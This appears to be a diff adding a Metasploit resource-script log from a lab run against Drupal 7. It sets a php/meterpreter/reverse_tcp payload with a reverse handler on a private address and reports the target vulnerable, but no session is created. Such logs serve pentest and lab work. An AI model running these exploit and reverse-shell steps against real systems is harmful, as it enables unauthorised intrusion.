@@ -1,0 +1,23 @@
+msf_rc=0 (drupal)
+[+] The target appears to be vulnerable. Version 7 appears to be vulnerable
+[*] Exploit completed, but no session was created.
+--- drupal full log tail
+resource (/tmp/p2/drupal.rc)> set TARGETURI /drupal/
+TARGETURI => /drupal/
+resource (/tmp/p2/drupal.rc)> set PAYLOAD php/meterpreter/reverse_tcp
+PAYLOAD => php/meterpreter/reverse_tcp
+resource (/tmp/p2/drupal.rc)> run
+[*] Started reverse TCP handler on 192.168.56.10:4447 
+[*] Running automatic check ("set AutoCheck false" to disable)
+[+] The target appears to be vulnerable. Version 7 appears to be vulnerable
+[*] Exploit completed, but no session was created.
+resource (/tmp/p2/drupal.rc)> sleep 30
+resource (/tmp/p2/drupal.rc)> sessions -l
+
+Active sessions
+===============
+
+No active sessions.
+
+resource (/tmp/p2/drupal.rc)> exit -y
+
